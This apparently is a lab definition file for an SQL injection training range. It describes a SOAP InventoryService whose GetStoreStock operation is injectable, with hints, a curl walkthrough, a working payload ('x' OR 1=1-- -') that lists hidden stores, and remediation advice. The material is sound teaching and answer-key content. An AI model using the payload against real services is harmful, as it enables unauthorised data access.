@@ -1,0 +1,94 @@
+# SOAP-01 — Store stock from the WSDL
+# Lab data for SQLi Range. The academy and the shop load the catalogue from these files; validators,
+# exploits and the vulnerable/secure implementations stay in services/nexamart.
+# Text fields may contain authored HTML. Placeholders filled per instance: {collab}, {marker},
+# {threshold}, {cap}.
+id: SOAP-01
+order: 33
+title: Store stock from the WSDL
+category: soap-api
+technique: where
+api: soap
+difficulty: Beginner
+engine: mysql
+optional: false
+cwe:
+- CWE-89
+summary: Read the WSDL to find an operation no client uses, then change what it selects.
+scenario: Suppliers sync stock with NexaMart through a SOAP service described by a WSDL. The supplier portal only ever calls
+  CheckAvailability, but the WSDL lists every operation, and GetStoreStock builds its query from the store code.
+objective: Through the InventoryService, list stock held in NexaMart locations that are not public (distribution centres,
+  the returns hub and the employee store, <code>stores.is_public = 0</code>).
+application:
+  feature: soap.inventory.store_stock
+  feature_name: Supplier SOAP InventoryService GetStoreStock
+  route: POST /soap/InventoryService (GetStoreStock)
+  parameter: storeCode (SOAP body element)
+  query_context: String literal in WHERE s.is_public = 1 AND s.code = '…'
+  verbose_errors: false
+  entry_point: /soap/InventoryService?wsdl
+completion:
+  validator: internal_store_rows
+  condition: The stock answer included at least one non-public location.
+  evidence: The cells of the stock query's rows are checked for the names of stores whose is_public flag is 0.
+prerequisites:
+- curl, or Burp Suite with the traffic of the tab the Launch button opened.
+- WHR-03 helps.
+learning_objectives:
+- 'Read a WSDL: operations, message elements, namespaces and the SOAPAction of each operation.'
+- Write a SOAP 1.1 request by hand from the WSDL alone.
+accounts: []
+hints:
+- The Suppliers page links each service's WSDL. Which operations does InventoryService have?
+- GetStoreStock takes one <code>storeCode</code>, such as <code>BOS-SEA</code>. Add a quote to it.
+- Make the condition after the store code always true and comment out the rest.
+solution:
+  walkthrough:
+  - text: 'Launch the lab and copy the shop tab''s <code>nexamart_session</code> cookie. Every request below sends it: without
+      it the service answers from the live store, not your lab.'
+    code: |-
+      SHOP=http://127.0.0.1:8380
+      C='nexamart_session=<your cookie value>'
+  - text: 'The Suppliers page links the WSDL. It lists six operations, their elements and their SOAPAction values:'
+    code: curl -s "$SHOP/soap/InventoryService?wsdl"
+  - text: 'Call GetStoreStock for a store you know (the store finder lists the public codes):'
+    code: |-
+      curl -s -b "$C" "$SHOP/soap/InventoryService" -H 'Content-Type: text/xml; charset=utf-8' \
+        -H 'SOAPAction: "urn:nexamart:supplier:inventory:2024#GetStoreStock"' --data-binary @- <<'XML'
+      <soap:Envelope xmlns:soap="http://schemas.xmlsoap.org/soap/envelope/" xmlns:inv="urn:nexamart:supplier:inventory:2024">
+        <soap:Body><inv:GetStoreStock><inv:storeCode>BOS-SEA</inv:storeCode></inv:GetStoreStock></soap:Body>
+      </soap:Envelope>
+      XML
+  - text: 'A quote in the code makes a server fault. An always-true condition returns every store''s stock:'
+    code: |-
+      curl -s -b "$C" "$SHOP/soap/InventoryService" -H 'Content-Type: text/xml; charset=utf-8' \
+        -H 'SOAPAction: "urn:nexamart:supplier:inventory:2024#GetStoreStock"' --data-binary @- <<'XML'
+      <soap:Envelope xmlns:soap="http://schemas.xmlsoap.org/soap/envelope/" xmlns:inv="urn:nexamart:supplier:inventory:2024">
+        <soap:Body><inv:GetStoreStock><inv:storeCode>x' OR 1=1-- -</inv:storeCode></inv:GetStoreStock></soap:Body>
+      </soap:Envelope>
+      XML
+  - text: Lines for the Edison and Reno distribution centres, the returns hub and the HQ employee store appear. Solved.
+source_to_sink:
+- 'Source: storeCode (SOAP body element) — sent to POST /soap/InventoryService (GetStoreStock).'
+- 'Feature: Supplier SOAP InventoryService GetStoreStock.'
+- While this lab runs in vulnerable mode the service dispatches to store_stock() in vulnerable/api_soap.py; otherwise the
+  parameterised store_stock() in repositories/api.py runs.
+- 'Sink: the value is concatenated into the SQL text (String literal in WHERE s.is_public = 1 AND s.code = ''…'') and executed
+  by Database.raw() on MySQL 8, as this lab''s own least-privilege account.'
+- 'Observed: The stock answer included at least one non-public location.'
+root_cause: 'The operation builds its SQL statement by inserting storeCode directly into the query text, so quotes, comments
+  and keywords in the input change the statement''s structure. That no client calls the operation did not protect it: the
+  WSDL publishes every operation, with the exact messages to send.'
+remediation: 'Keep the SQL text fixed and pass every value as a driver parameter (%s placeholders), as store_stock() in
+  repositories/api.py does. Remove operations nobody needs from the service and its WSDL. Defence in depth: a least-privilege
+  database account per application, statement timeouts and generic faults.'
+reset:
+  procedure: drops this lab's database and its database account, clones a fresh copy from the MySQL 8 template, creates
+    a new least-privilege account and writes newly randomised secrets. The instance's generation number goes up, so any
+    shop session still bound to the old instance is signed out. Your progress record (solved before, hints, solution viewed)
+    is kept.
+code:
+  vulnerability: NXV-SOAP-01
+  vulnerable: nexamart.storefront.vulnerable.api_soap.store_stock
+  secure: nexamart.storefront.repositories.api.store_stock
+regression_test: tests/test_labs.py::x_soap01
